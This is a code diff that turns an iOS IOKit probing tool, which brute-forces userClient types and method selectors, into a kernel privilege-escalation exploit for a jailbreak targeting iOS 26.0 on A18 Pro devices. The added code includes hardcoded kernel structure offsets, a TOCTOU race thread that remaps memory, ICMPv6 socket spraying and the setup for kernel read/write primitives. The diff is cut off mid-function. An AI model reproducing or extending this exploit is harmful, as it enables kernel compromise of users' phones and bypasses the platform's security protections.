@@ -1,540 +1,1440 @@
 //
-//  SmartIO.m — Stage 0 IOKit Probe (Kernel-type exploit)
+//  silentIO.m — DarkSword pe_v2 kernel exploit (A18 Pro)
 //
-//  Registered as DPExploitType=Kernel so Dopamine runs us FIRST,
-//  bypassing DarkSword entirely. Pure IOKit recon — no kernel r/w needed.
+//  Dopamine kernel-type exploit bundle: TOCTOU race → ICMPv6 socket
+//  corruption → early kernel r/w → kernel_base discovery.
 //
-//  Target: A18 Pro (t8140, iPhone17,1/2), iOS 26.0 (23A341)
+//  Target: A18 Pro (t8140), iOS 26.0 (xnu-11417), ARM64
+//
+//  Ported from: d1y/cyanide-ios kexploit_opa334.m (pe_v2 path)
+//  Offsets: W0lfSword verified values for xnu-11417 (2026-08-31)
 //
 
 #import <Foundation/Foundation.h>
-#include <IOKit/IOKitLib.h>
-#include <mach/mach.h>
-#include <sys/utsname.h>
-#include <sys/sysctl.h>
+#import <mach/mach.h>
+#import <mach-o/dyld.h>
+#import <sys/socket.h>
+#import <sys/uio.h>
+#import <sys/syscall.h>
+#import <sys/fileport.h>
+#import <sys/utsname.h>
+#import <pthread.h>
+#import <fcntl.h>
+#import <unistd.h>
+#import <errno.h>
+#import <setjmp.h>
+#import <IOSurface/IOSurfaceRef.h>
 
-#include "smartio_fw_offsets.h"
+// ===== Private API forward declarations =====
 
-/* ---- helpers ---- */
-static void smio_print_hex(const uint8_t *b, size_t n)
-{
-    for (size_t i = 0; i < n; i++) printf("%02x", b[i]);
-    printf("\n");
+void IOSurfacePrefetchPages(IOSurfaceRef surface);
+
+kern_return_t mach_vm_map(vm_map_t target_task, mach_vm_address_t *address,
+                          mach_vm_size_t size, mach_vm_offset_t mask, int flags,
+                          mem_entry_name_port_t object,
+                          memory_object_offset_t offset, boolean_t copy,
+                          vm_prot_t cur_protection, vm_prot_t max_protection,
+                          vm_inherit_t inheritance);
+kern_return_t mach_vm_allocate(vm_map_t target, mach_vm_address_t *address,
+                               mach_vm_size_t size, int flags);
+kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
+                                 mach_vm_size_t size);
+
+// ===== Protocol constants =====
+
+#define IPPROTO_ICMPV6 58
+#define ICMP6_FILTER   18
+
+// ===== xnu proc_info =====
+
+#define PROC_PIDFILEPORTSOCKETINFO     3
+#define PROC_INFO_CALL_PIDFILEPORTINFO 0x6
+
+// ===== OOB parameters =====
+
+#define OOB_OFFSET    0x100
+#define OOB_SIZE      0xf00
+#define OOB_PAGES_NUM 2
+
+// ===== Early KRW length (sizeof struct icmp6_filter = 32) =====
+
+#define EARLY_KRW_LENGTH 32
+
+// ===== pe_v2 tuning constants =====
+
+#define FAST_SOCKET_PORTS_MAX          32768
+#define FAST_TARGET_GENCNT_MAX         256
+#define RELEASE_PACE_EVERY             512
+#define RELEASE_PACE_US                1000
+#define WIRED_DEALLOC_PACE_EVERY       2048
+#define WIRED_DEALLOC_PACE_US          1000
+#define PE_V2_MIN_NEW_SOCKETS_PER_PAGE 128
+#define PE_V2_MAX_FREED_WIRED_PER_MAPPING 64
+#define PE_V2_MAX_MAPPING_RECYCLES     4
+#define PE_V2_RECYCLE_WAIT_SECONDS     3
+#define PHYSICAL_OOB_READ_RETRY_LIMIT  8
+#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 8
+#define MAX_MLOCK                      4096
+
+// ===== Kernel struct field offsets — iOS 26.0 (xnu-11417) =====
+// Source: W0lfSword XPF-verified values (2026-08-31)
+
+static uint64_t off_inpcb_inp_depend6_inp6_icmp6filt = 0x148;
+static uint64_t off_inpcb_inp_depend6_inp6_chksum    = 0x150;
+static uint64_t off_inpcb_inp_socket                  = 0x40;
+static uint64_t off_socket_so_usecount                = 0x23c;
+static uint64_t off_inpcb_inp_list_le_next            = 0x20;
+static uint64_t off_inpcb_inp_pcbinfo                 = 0x38;
+static uint64_t off_inpcbinfo_ipi_zone                = 0x68;
+static uint64_t off_kalloc_type_view_kt_zv_zv_name    = 0x10;
+
+// ===== Fatal error handling =====
+
+static jmp_buf g_exploit_jmpbuf;
+
+#define FAILURE(c) do {                                                  \
+    printf("[-] FATAL %s:%d\n", __FUNCTION__, __LINE__);                 \
+    fflush(stdout);                                                      \
+    longjmp(g_exploit_jmpbuf, (c) ? (c) : 1);                           \
+} while(0)
+
+// ===== Utility functions =====
+
+static inline bool is_kaddr_valid(uint64_t addr) {
+    uint16_t top = (uint16_t)(addr >> 48);
+    return top == 0xFFFF || top == 0xFFFE;
 }
 
-static void smio_dump_value(const char *key, CFTypeRef val, int depth)
-{
-    CFTypeID t = CFGetTypeID(val);
-    if (t == CFDataGetTypeID()) {
-        CFIndex len = CFDataGetLength((CFDataRef)val);
-        const uint8_t *b = CFDataGetBytePtr((CFDataRef)val);
-        printf("[S0] %s: data len=%llu ", key, (unsigned long long)len);
-        smio_print_hex(b, (size_t)(len > 32 ? 32 : len));
-        if (len >= 16 && len % 8 == 0) {
-            printf("[S0]   u64:");
-            for (CFIndex i = 0; i + 8 <= len && i < 64; i += 8) {
-                uint64_t v;
-                memcpy(&v, b + i, 8);
-                printf(" 0x%016llx", (unsigned long long)v);
-            }
-            printf("\n");
-        }
-    } else if (t == CFDictionaryGetTypeID()) {
-        CFIndex cnt = CFDictionaryGetCount((CFDictionaryRef)val);
-        printf("[S0] %s: dict (%lld keys)\n", key, (long long)cnt);
-        if (depth < 1 && cnt > 0 && cnt <= 64) {
-            const void *keys[64], *vals[64];
-            CFDictionaryGetKeysAndValues((CFDictionaryRef)val, keys, vals);
-            for (CFIndex i = 0; i < cnt; i++) {
-                char k2[128] = "?";
-                CFStringRef ks = (CFStringRef)keys[i];
-                if (ks && CFGetTypeID(ks) == CFStringGetTypeID())
-                    CFStringGetCString(ks, k2, sizeof(k2), kCFStringEncodingUTF8);
-                char k3[160];
-                snprintf(k3, sizeof(k3), "%s.%s", key, k2);
-                smio_dump_value(k3, vals[i], depth + 1);
-            }
-        }
-    } else if (t == CFStringGetTypeID()) {
-        char s[256] = "?";
-        CFStringGetCString((CFStringRef)val, s, sizeof(s), kCFStringEncodingUTF8);
-        printf("[S0] %s: str \"%s\"\n", key, s);
-    } else if (t == CFNumberGetTypeID()) {
-        long long v = 0;
-        CFNumberGetValue((CFNumberRef)val, kCFNumberLongLongType, &v);
-        printf("[S0] %s: num %lld (0x%llx)\n", key, v, (unsigned long long)v);
-    } else if (t == CFBooleanGetTypeID()) {
-        printf("[S0] %s: bool %d\n", key, CFBooleanGetValue((CFBooleanRef)val));
-    } else {
-        printf("[S0] %s: <type %lu>\n", key, (unsigned long)t);
+static void memset64(void *ptr, uint64_t val, size_t size) {
+    uint8_t *p = ptr;
+    for (uint64_t i = 0; i < size; i += sizeof(uint64_t)) {
+        *(uint64_t *)&p[i] = val;
     }
 }
 
-/* ---- Probe 1: DeviceTree memory map ---- */
-static int probe_devtree_memmap(uint64_t *candidates, int max)
-{
-    int n = 0;
+#ifdef __arm64e__
+static uint64_t __attribute__((naked)) __xpaci(uint64_t a) {
+    asm(".long 0xDAC143E0"); // XPACI X0
+    asm("ret");
+}
+#else
+#define __xpaci(x) (x)
+#endif
 
-    io_registry_entry_t entry = IORegistryEntryFromPath(MACH_PORT_NULL,
-                                                        "IODeviceTree:/chosen/memory-map");
-    if (!entry) {
-        printf("[S0-DT] /chosen/memory-map NOT FOUND\n");
-        entry = IORegistryEntryFromPath(MACH_PORT_NULL, "IODeviceTree:/memorymap");
-        if (!entry) { printf("[S0-DT] /memorymap NOT FOUND either\n"); return 0; }
-        printf("[S0-DT] fallback /memorymap found\n");
-    }
+// ===== Globals =====
 
-    CFMutableDictionaryRef props = NULL;
-    if (IORegistryEntryCreateCFProperties(entry, &props, kCFAllocatorDefault, 0) != KERN_SUCCESS || !props) {
-        printf("[S0-DT] CreateCFProperties FAILED\n");
-        IOObjectRelease(entry);
-        return 0;
-    }
+static uint64_t g_kernel_base  = 0;
+static uint64_t g_kernel_slide = 0;
 
-    CFIndex cnt = CFDictionaryGetCount(props);
-    const void *keys[128], *vals[128];
-    CFIndex dump = cnt > 128 ? 128 : cnt;
-    CFDictionaryGetKeysAndValues(props, keys, vals);
-    printf("[S0-DT] /chosen/memory-map: %lld keys\n", (long long)cnt);
+static int readFd  = -1;
+static int writeFd = -1;
 
-    for (CFIndex i = 0; i < dump; i++) {
-        char key[128] = "?";
-        CFStringRef ks = (CFStringRef)keys[i];
-        if (ks && CFGetTypeID(ks) == CFStringGetTypeID())
-            CFStringGetCString(ks, key, sizeof(key), kCFStringEncodingUTF8);
-        smio_dump_value(key, vals[i], 0);
+static int highestSuccessIdx = 0;
+static int successReadCount  = 0;
+static struct iovec iov;
+static uint64_t randomMarker;
+static uint64_t wiredPageMarker;
+static mach_port_t pcObject       = MACH_PORT_NULL;
+static mach_vm_address_t pcAddress = 0;
+static mach_vm_size_t pcSize;
 
-        if (n < max && CFGetTypeID(vals[i]) == CFDataGetTypeID()) {
-            CFIndex len = CFDataGetLength((CFDataRef)vals[i]);
-            if (len == 16) {
-                uint64_t paddr, plen;
-                memcpy(&paddr, CFDataGetBytePtr((CFDataRef)vals[i]), 8);
-                memcpy(&plen, CFDataGetBytePtr((CFDataRef)vals[i]) + 8, 8);
-                if (paddr != 0 && (paddr & 0x3FFF) == 0 && plen >= 0x100000) {
-                    printf("[S0-CAND] %s: PA=0x%016llx size=0x%llx\n",
-                           key, (unsigned long long)paddr, (unsigned long long)plen);
-                    if (plen <= 0x2000000 && n < max) candidates[n++] = paddr;
-                }
-            }
-        }
-    }
-    CFRelease(props);
-    IOObjectRelease(entry);
+static NSMutableArray<NSNumber *> *socketPorts;
+static NSMutableArray<NSNumber *> *socketPcbIds;
+#define GETSOCKOPT_READ_LEN 32
+static void *getsockoptReadData = NULL;
 
-    io_registry_entry_t ce = IORegistryEntryFromPath(MACH_PORT_NULL,
-                                                     "IODeviceTree:/chosen/carveout-memory-map");
-    if (ce) {
-        CFMutableDictionaryRef cprops = NULL;
-        if (IORegistryEntryCreateCFProperties(ce, &cprops, kCFAllocatorDefault, 0) == KERN_SUCCESS && cprops) {
-            CFIndex ccnt = CFDictionaryGetCount(cprops);
-            const void *ckeys[64], *cvals[64];
-            CFIndex cdump = ccnt > 64 ? 64 : ccnt;
-            CFDictionaryGetKeysAndValues(cprops, ckeys, cvals);
-            printf("[S0-DT] /chosen/carveout-memory-map: %lld keys\n", (long long)ccnt);
-            for (CFIndex i = 0; i < cdump; i++) {
-                char ckey[128] = "?";
-                CFStringRef cks = (CFStringRef)ckeys[i];
-                if (cks && CFGetTypeID(cks) == CFStringGetTypeID())
-                    CFStringGetCString(cks, ckey, sizeof(ckey), kCFStringEncodingUTF8);
-                smio_dump_value(ckey, cvals[i], 0);
-            }
-            CFRelease(cprops);
-        }
-        IOObjectRelease(ce);
-    } else {
-        printf("[S0-DT] /chosen/carveout-memory-map NOT FOUND\n");
-    }
+static bool fastSocketMode = false;
+static mach_port_t fastSocketPorts[FAST_SOCKET_PORTS_MAX];
+static uint64_t fastSocketPcbIds[FAST_SOCKET_PORTS_MAX];
+static uint64_t fastSocketPortsCount = 0;
+static uint64_t fastTargetInpGencntList[FAST_TARGET_GENCNT_MAX];
+static int fastTargetInpGencntCount = 0;
 
-    return n;
+static volatile uint8_t goSync         = 0;
+static volatile uint8_t raceSync       = 0;
+static volatile uint8_t freeThreadStart = 0;
+static volatile mach_vm_address_t freeTarget     = 0;
+static volatile mach_vm_size_t    freeTargetSize = 0;
+static volatile mem_entry_name_port_t     targetObject       = MACH_PORT_NULL;
+static volatile memory_object_offset_t    targetObjectOffset = 0;
+static uint64_t freeThreadMapFailureCount = 0;
+
+static struct {
+    uint64_t address;
+    IOSurfaceRef surface;
+} gMlockDict[MAX_MLOCK];
+static int gMlockDictCount = 0;
+
+static int controlSocket    = -1;
+static int rwSocket         = -1;
+static uint64_t controlSocketPcb = 0;
+static uint64_t rwSocketPcb      = 0;
+static uint8_t controlData[EARLY_KRW_LENGTH];
+
+#define TARGET_FILE_SIZE (PAGE_SIZE * 0x2)
+static void *default_file_content;
+static char executablePath[1024];
+static const char *executableName;
+
+#define MAX_PROCESS_MARKERS    8
+#define PROCESS_MARKER_MAX_LEN 64
+static char processMarkers[MAX_PROCESS_MARKERS][PROCESS_MARKER_MAX_LEN];
+static size_t processMarkerCount = 0;
+static char guestExecutableName[PROCESS_MARKER_MAX_LEN];
+static char kernelProcessName[PROCESS_MARKER_MAX_LEN];
+static char hostExecutableName[PROCESS_MARKER_MAX_LEN];
+
+static pthread_t freeThread;
+static bool freeThreadCreated = false;
+static pthread_mutex_t krwLock = PTHREAD_MUTEX_INITIALIZER;
+
+// ===== Forward declarations =====
+
+static void sockets_release(NSMutableArray *ports, NSMutableArray *pcbIds);
+static void sockets_release_fast(void);
+static void surface_munlock_all(void);
+static void set_target_kaddr(uint64_t where);
+static void early_kread(uint64_t where, void *read_buf, size_t size);
+static uint64_t early_kread64(uint64_t where);
+static void early_kwrite64(uint64_t where, uint64_t what);
+static void early_kwrite32bytes(uint64_t where, uint8_t writeBuf[EARLY_KRW_LENGTH]);
+
+// ===== IOSurface mlock/munlock =====
+
+static IOSurfaceRef create_surface_with_address(uint64_t address, uint64_t size) {
+    IOSurfaceRef surface = IOSurfaceCreate((__bridge CFDictionaryRef)@{
+        @"IOSurfaceAddress"   : @(address),
+        @"IOSurfaceAllocSize" : @(size)
+    });
+    if (surface)
+        IOSurfacePrefetchPages(surface);
+    return surface;
 }
 
-/* ---- Probe 2: IOKit SmartIO — brute-force userClient types ---- */
-static void probe_smartio_deep(void)
-{
-    printf("[S05] === Stage 0.5: Deep SmartIO probe ===\n");
+static void surface_mlock(uint64_t address, uint64_t size) {
+    IOSurfaceRef surface = create_surface_with_address(address, size);
+    if (surface && gMlockDictCount < MAX_MLOCK) {
+        gMlockDict[gMlockDictCount].address = address;
+        gMlockDict[gMlockDictCount].surface = surface;
+        gMlockDictCount++;
+    }
+}
 
-    const char *targets[] = {
-        "AppleSmartIO",
-        "AppleSmartIOASCv7",
-        "RTBuddyService",
-        "AppleRTBuddyEndpoint",
-        "AppleSmartIOEndpoint",
-        "AppleSmartIODMA",
-        "AppleASCService",
-        "IOGPUDevice",
-        "AppleANS3NVMeController",
-        "AppleSPU",
-        "IODMAController",
-        NULL
-    };
+static void surface_munlock(uint64_t address, uint64_t size) {
+    (void)size;
+    for (int i = 0; i < gMlockDictCount; i++) {
+        if (gMlockDict[i].address == address && gMlockDict[i].surface) {
+            CFRelease(gMlockDict[i].surface);
+            gMlockDict[i] = gMlockDict[--gMlockDictCount];
+            memset(&gMlockDict[gMlockDictCount], 0, sizeof(gMlockDict[gMlockDictCount]));
+            return;
+        }
+    }
+}
 
-    for (int t = 0; targets[t]; t++) {
-        CFMutableDictionaryRef match = IOServiceMatching(targets[t]);
-        if (!match) continue;
+static void surface_munlock_all(void) {
+    while (gMlockDictCount > 0) {
+        int idx = gMlockDictCount - 1;
+        if (gMlockDict[idx].surface)
+            CFRelease(gMlockDict[idx].surface);
+        memset(&gMlockDict[idx], 0, sizeof(gMlockDict[idx]));
+        gMlockDictCount--;
+    }
+}
 
-        io_iterator_t iter = 0;
-        if (IOServiceGetMatchingServices(MACH_PORT_NULL, match, &iter) != KERN_SUCCESS)
+// ===== Cleanup =====
+
+static void kexploit_preflight_cleanup(void) {
+    if (freeThreadCreated) {
+        freeThreadStart = 1;
+        goSync = 1;
+        raceSync = 1;
+        usleep(10000);
+        goSync = 0;
+        raceSync = 1;
+        pthread_join(freeThread, NULL);
+        freeThreadCreated = false;
+    }
+
+    sockets_release_fast();
+    fastSocketMode = false;
+    fastTargetInpGencntCount = 0;
+    memset(fastTargetInpGencntList, 0, sizeof(fastTargetInpGencntList));
+
+    if (socketPorts && socketPcbIds)
+        sockets_release(socketPorts, socketPcbIds);
+    socketPorts = nil;
+    socketPcbIds = nil;
+
+    surface_munlock_all();
+
+    if (pcAddress && pcSize) {
+        mach_vm_deallocate(mach_task_self(), pcAddress, pcSize);
+        pcAddress = 0;
+        pcSize = 0;
+    }
+    if (pcObject != MACH_PORT_NULL) {
+        mach_port_deallocate(mach_task_self(), pcObject);
+        pcObject = MACH_PORT_NULL;
+    }
+
+    if (readFd >= 0)  { close(readFd);  readFd  = -1; }
+    if (writeFd >= 0) { close(writeFd); writeFd = -1; }
+    if (controlSocket >= 0) { close(controlSocket); controlSocket = -1; }
+    if (rwSocket >= 0)      { close(rwSocket);      rwSocket      = -1; }
+
+    if (getsockoptReadData) { free(getsockoptReadData); getsockoptReadData = NULL; }
+    if (default_file_content) { free(default_file_content); default_file_content = NULL; }
+
+    highestSuccessIdx = 0;
+    successReadCount  = 0;
+    pcSize = 0;
+    controlSocketPcb = 0;
+    rwSocketPcb      = 0;
+    memset(controlData, 0, sizeof(controlData));
+    goSync = 0;
+    raceSync = 0;
+    freeThreadStart = 0;
+    freeTarget = 0;
+    freeTargetSize = 0;
+    targetObject = MACH_PORT_NULL;
+    targetObjectOffset = 0;
+    freeThreadMapFailureCount = 0;
+}
+
+// ===== Init helpers =====
+
+static void init_globals(void) {
+    kexploit_preflight_cleanup();
+    socketPorts  = [NSMutableArray new];
+    socketPcbIds = [NSMutableArray new];
+    getsockoptReadData  = calloc(1, GETSOCKOPT_READ_LEN);
+    randomMarker     = (uint64_t)arc4random() << 32 | arc4random();
+    wiredPageMarker  = (uint64_t)arc4random() << 32 | arc4random();
+    default_file_content = calloc(1, TARGET_FILE_SIZE);
+    memset64(default_file_content, randomMarker, TARGET_FILE_SIZE);
+    memset(gMlockDict, 0, sizeof(gMlockDict));
+    gMlockDictCount = 0;
+}
+
+static void create_target_file(const char *path) {
+    FILE *f = fopen(path, "w");
+    fwrite(default_file_content, 1, TARGET_FILE_SIZE, f);
+    fclose(f);
+}
+
+static void init_target_file(void) {
+    char *read_file_path  = calloc(1, 1024);
+    char *write_file_path = calloc(1, 1024);
+    confstr(_CS_DARWIN_USER_TEMP_DIR, read_file_path,  1024);
+    confstr(_CS_DARWIN_USER_TEMP_DIR, write_file_path, 1024);
+
+    char rfn[100], wfn[100];
+    snprintf(rfn, 100, "/%u", arc4random());
+    snprintf(wfn, 100, "/%u", arc4random());
+    strcat(read_file_path, rfn);
+    strcat(write_file_path, wfn);
+
+    create_target_file(read_file_path);
+    create_target_file(write_file_path);
+
+    readFd  = open(read_file_path,  O_RDWR);
+    writeFd = open(write_file_path, O_RDWR);
+    printf("[+] readFd: %d\n", readFd);
+    printf("[+] writeFd: %d\n", writeFd);
+
+    remove(read_file_path);
+    remove(write_file_path);
+    fcntl(readFd,  F_NOCACHE, 1);
+    fcntl(writeFd, F_NOCACHE, 1);
+    free(read_file_path);
+    free(write_file_path);
+}
+
+// ===== Process markers =====
+
+static void add_process_marker(const char *marker) {
+    if (!marker || marker[0] == '\0') return;
+    size_t len = strnlen(marker, PROCESS_MARKER_MAX_LEN - 1);
+    if (len == 0) return;
+    for (size_t i = 0; i < processMarkerCount; i++) {
+        if (strncmp(processMarkers[i], marker, PROCESS_MARKER_MAX_LEN) == 0)
+            return;
+    }
+    if (processMarkerCount >= MAX_PROCESS_MARKERS) return;
+    memset(processMarkers[processMarkerCount], 0, PROCESS_MARKER_MAX_LEN);
+    memcpy(processMarkers[processMarkerCount], marker, len);
+    processMarkerCount++;
+}
+
+static void add_process_marker_variants(const char *marker) {
+    add_process_marker(marker);
+    size_t len = strnlen(marker ?: "", PROCESS_MARKER_MAX_LEN - 1);
+    if (len > 15) {
+        char truncated[16] = {0};
+        memcpy(truncated, marker, 15);
+        add_process_marker(truncated);
+    }
+}
+
+static void init_process_markers(void) {
+    memset(processMarkers, 0, sizeof(processMarkers));
+    memset(guestExecutableName, 0, sizeof(guestExecutableName));
+    memset(kernelProcessName, 0, sizeof(kernelProcessName));
+    memset(hostExecutableName, 0, sizeof(hostExecutableName));
+    processMarkerCount = 0;
+
+    uint32_t sz = sizeof(executablePath);
+    if (_NSGetExecutablePath(executablePath, &sz) != 0)
+        executablePath[0] = '\0';
+
+    const char *guestName = executablePath[0] ? strrchr(executablePath, '/') : NULL;
+    guestName = guestName ? guestName + 1 : executablePath;
+    if (guestName && guestName[0]) {
+        snprintf(guestExecutableName, sizeof(guestExecutableName), "%s", guestName);
+        executableName = guestExecutableName;
+    }
+
+    NSString *processName = [NSProcessInfo processInfo].processName;
+    if (processName.length > 0)
+        snprintf(hostExecutableName, sizeof(hostExecutableName), "%s", processName.UTF8String);
+
+    const char *progName = getprogname();
+    if (progName && progName[0])
+        snprintf(kernelProcessName, sizeof(kernelProcessName), "%s", progName);
+
+    add_process_marker_variants(guestExecutableName);
+    add_process_marker_variants(kernelProcessName);
+    add_process_marker_variants(hostExecutableName);
+
+    printf("[i] process markers: guest='%s' host='%s' kernel='%s'\n",
+           guestExecutableName[0] ? guestExecutableName : "(unknown)",
+           hostExecutableName[0]  ? hostExecutableName  : "(unknown)",
+           kernelProcessName[0]   ? kernelProcessName   : "(unknown)");
+    for (size_t i = 0; i < processMarkerCount; i++)
+        printf("[i] marker[%zu]=%s\n", i, processMarkers[i]);
+}
+
+// ===== Free thread (TOCTOU race partner) =====
+
+static void *free_thread_func(void *arg) {
+    while (freeThreadStart == 0)
+        ;
+
+    mach_vm_address_t ft = freeTarget;
+    mach_vm_size_t ftSize = freeTargetSize;
+
+    while (goSync == 0)
+        ;
+
+    while (goSync != 0) {
+        while (raceSync == 0)
+            ;
+
+        mach_port_t currentTargetObject = targetObject;
+        memory_object_offset_t currentTargetObjectOffset = targetObjectOffset;
+        if (currentTargetObject == MACH_PORT_NULL || ft == 0 || ftSize == 0) {
+            raceSync = 0;
             continue;
-
-        io_service_t svc;
-        int svc_idx = 0;
-        while ((svc = IOIteratorNext(iter)) != 0) {
-            svc_idx++;
-            io_name_t name = {0}, cls = {0};
-            IORegistryEntryGetName(svc, name);
-            IOObjectGetClass(svc, cls);
-            printf("[S05] %s #%d: name=\"%s\" class=\"%s\"\n",
-                   targets[t], svc_idx, name, cls);
-
-            /* dump all registry properties */
-            CFMutableDictionaryRef props = NULL;
-            if (IORegistryEntryCreateCFProperties(svc, &props, kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
-                CFIndex pcnt = CFDictionaryGetCount(props);
-                printf("[S05]   properties: %lld keys\n", (long long)pcnt);
-                const void *pkeys[64], *pvals[64];
-                CFIndex pd = pcnt > 64 ? 64 : pcnt;
-                CFDictionaryGetKeysAndValues(props, pkeys, pvals);
-                for (CFIndex pi = 0; pi < pd; pi++) {
-                    char pk[128] = "?";
-                    CFStringRef pks = (CFStringRef)pkeys[pi];
-                    if (pks && CFGetTypeID(pks) == CFStringGetTypeID())
-                        CFStringGetCString(pks, pk, sizeof(pk), kCFStringEncodingUTF8);
-                    smio_dump_value(pk, pvals[pi], 0);
-                }
-                CFRelease(props);
-            }
-
-            /* walk IOService plane parents */
-            io_registry_entry_t parent = 0;
-            if (IORegistryEntryGetParentEntry(svc, "IOService", &parent) == KERN_SUCCESS && parent) {
-                io_name_t pname = {0}, pcls = {0};
-                IORegistryEntryGetName(parent, pname);
-                IOObjectGetClass(parent, pcls);
-                printf("[S05]   parent(IOService): name=\"%s\" class=\"%s\"\n", pname, pcls);
-                IOObjectRelease(parent);
-            }
-
-            /* brute-force userClient types 0–31 */
-            printf("[S05]   --- userClient type scan ---\n");
-            for (uint32_t uctype = 0; uctype < 32; uctype++) {
-                io_connect_t conn = 0;
-                kern_return_t kr = IOServiceOpen(svc, mach_task_self(), uctype, &conn);
-                if (kr == KERN_SUCCESS && conn) {
-                    printf("[S05]   TYPE %u: OPEN OK! conn=0x%x\n", uctype, conn);
-
-                    /* try to call externalMethod selectors 0–7 with empty input */
-                    for (uint32_t sel = 0; sel < 8; sel++) {
-                        uint64_t out_scalar[4] = {0};
-                        uint32_t out_cnt = 4;
-                        kr = IOConnectCallScalarMethod(conn, sel, NULL, 0,
-                                                       out_scalar, &out_cnt);
-                        if (kr == KERN_SUCCESS) {
-                            printf("[S05]     sel[%u] OK! out_cnt=%u", sel, out_cnt);
-                            for (uint32_t oi = 0; oi < out_cnt; oi++)
-                                printf(" 0x%llx", (unsigned long long)out_scalar[oi]);
-                            printf("\n");
-                        } else {
-                            printf("[S05]     sel[%u] = 0x%x (%s)\n",
-                                   sel, kr, mach_error_string(kr));
-                        }
-                    }
-
-                    /* try structMethod sel 0 with small output buffer */
-                    char struct_out[256] = {0};
-                    size_t struct_out_sz = sizeof(struct_out);
-                    kr = IOConnectCallStructMethod(conn, 0, NULL, 0,
-                                                   struct_out, &struct_out_sz);
-                    if (kr == KERN_SUCCESS && struct_out_sz > 0) {
-                        printf("[S05]     structMethod[0] OK! out_sz=%zu ", struct_out_sz);
-                        smio_print_hex((uint8_t *)struct_out,
-                                       struct_out_sz > 64 ? 64 : struct_out_sz);
-                    } else {
-                        printf("[S05]     structMethod[0] = 0x%x (%s)\n",
-                               kr, mach_error_string(kr));
-                    }
-
-                    IOServiceClose(conn);
-                } else if (kr != 0xe00002c7 && kr != 0xe00002c2) {
-                    /* print non-trivial errors (skip common unsupported/badarg) */
-                    printf("[S05]   TYPE %u: 0x%x (%s)\n", uctype, kr, mach_error_string(kr));
-                }
-            }
-
-            /* only deep-scan first 2 instances per service class */
-            if (svc_idx >= 2) {
-                printf("[S05]   (skipping remaining instances)\n");
-                IOObjectRelease(svc);
-                break;
-            }
-            IOObjectRelease(svc);
         }
-        IOObjectRelease(iter);
-    }
 
+        mach_vm_address_t addr = ft;
+        kern_return_t kr =
+            mach_vm_map(mach_task_self(), &addr, ftSize, 0,
+                        VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, currentTargetObject,
+                        currentTargetObjectOffset, 0, VM_PROT_DEFAULT,
+                        VM_PROT_DEFAULT, VM_INHERIT_NONE);
+
+        if (kr != KERN_SUCCESS) {
+            freeThreadMapFailureCount++;
+            if ((freeThreadMapFailureCount & 0xff) == 1) {
+                printf("[-] free_thread: mach_vm_map race miss: kr=%#x\n", kr);
+            }
+            raceSync = 0;
+            continue;
+        }
+        raceSync = 0;
+    }
+    return NULL;
 }
 
-/* ---- Probe 2b: broad IOKit scan — try to open EVERYTHING ---- */
-static void probe_iokit_broad(void)
-{
-    printf("[BROAD] === Scanning ALL IOKit services for openable ones ===\n");
+// ===== Socket spray =====
 
-    io_iterator_t iter = 0;
-    kern_return_t kr = IOServiceGetMatchingServices(MACH_PORT_NULL,
-                            IOServiceMatching("IOService"), &iter);
+static fileport_t spray_socket(NSMutableArray *ports, NSMutableArray *pcbIds) {
+    pthread_set_qos_class_self_np(QOS_CLASS_BACKGROUND, 0);
+    int fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
+    if (fd == -1) {
+        printf("[-] socket create failed\n");
+        return fd;
+    }
+    pthread_set_qos_class_self_np(QOS_CLASS_USER_INITIATED, 0);
+
+    fileport_t port = 0;
+    fileport_makeport(fd, &port);
+    close(fd);
+
+    static uint8_t socketInfo[0x400];
+    memset(socketInfo, 0, sizeof(socketInfo));
+    errno = 0;
+    int r = syscall(SYS_proc_info, PROC_INFO_CALL_PIDFILEPORTINFO, getpid(),
+                    PROC_PIDFILEPORTSOCKETINFO, port, socketInfo, sizeof(socketInfo));
+    if (r < (int)(0x110 + sizeof(uint64_t))) {
+        printf("[-] spray_socket: proc_info failed res=%d errno=%d\n", r, errno);
+        mach_port_deallocate(mach_task_self(), port);
+        return (fileport_t)-1;
+    }
+    uint64_t inp_gencnt = *(uint64_t *)(socketInfo + 0x110);
+
+    [ports addObject:@(port)];
+    [pcbIds addObject:@(inp_gencnt)];
+    return port;
+}
+
+static void sockets_release(NSMutableArray *ports, NSMutableArray *pcbIds) {
+    uint64_t released = 0;
+    while (ports.lastObject) {
+        mach_port_deallocate(mach_task_self(),
+                             ((NSNumber *)ports.lastObject).unsignedIntValue);
+        [ports removeLastObject];
+        [pcbIds removeLastObject];
+        released++;
+        if ((released % RELEASE_PACE_EVERY) == 0)
+            usleep(RELEASE_PACE_US);
+    }
+}
+
+static fileport_t spray_socket_fast(void) {
+    if (fastSocketPortsCount >= FAST_SOCKET_PORTS_MAX)
+        return (fileport_t)-1;
+
+    pthread_set_qos_class_self_np(QOS_CLASS_BACKGROUND, 0);
+    int fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
+    pthread_set_qos_class_self_np(QOS_CLASS_USER_INITIATED, 0);
+    if (fd == -1) return (fileport_t)-1;
+
+    fileport_t port = 0;
+    int fpmRes = fileport_makeport(fd, &port);
+    close(fd);
+    if (port == 0) {
+        printf("[-] spray_socket_fast: fileport_makeport failed res=%d errno=%d\n",
+               fpmRes, errno);
+        return (fileport_t)-1;
+    }
+
+    static uint8_t socketInfo[0x400];
+    memset(socketInfo, 0, sizeof(socketInfo));
+    errno = 0;
+    int r = syscall(SYS_proc_info, PROC_INFO_CALL_PIDFILEPORTINFO, getpid(),
+                    PROC_PIDFILEPORTSOCKETINFO, port, socketInfo, sizeof(socketInfo));
+    if (r < (int)(0x110 + sizeof(uint64_t))) {
+        printf("[-] spray_socket_fast: proc_info failed res=%d errno=%d\n", r, errno);
+        mach_port_deallocate(mach_task_self(), port);
+        return (fileport_t)-1;
+    }
+
+    fastSocketPorts[fastSocketPortsCount]  = port;
+    fastSocketPcbIds[fastSocketPortsCount] = *(uint64_t *)(socketInfo + 0x110);
+    fastSocketPortsCount++;
+    return port;
+}
+
+static void sockets_release_fast(void) {
+    for (uint64_t i = 0; i < fastSocketPortsCount; i++) {
+        if (fastSocketPorts[i] != MACH_PORT_NULL)
+            mach_port_deallocate(mach_task_self(), fastSocketPorts[i]);
+        if (((i + 1) % RELEASE_PACE_EVERY) == 0)
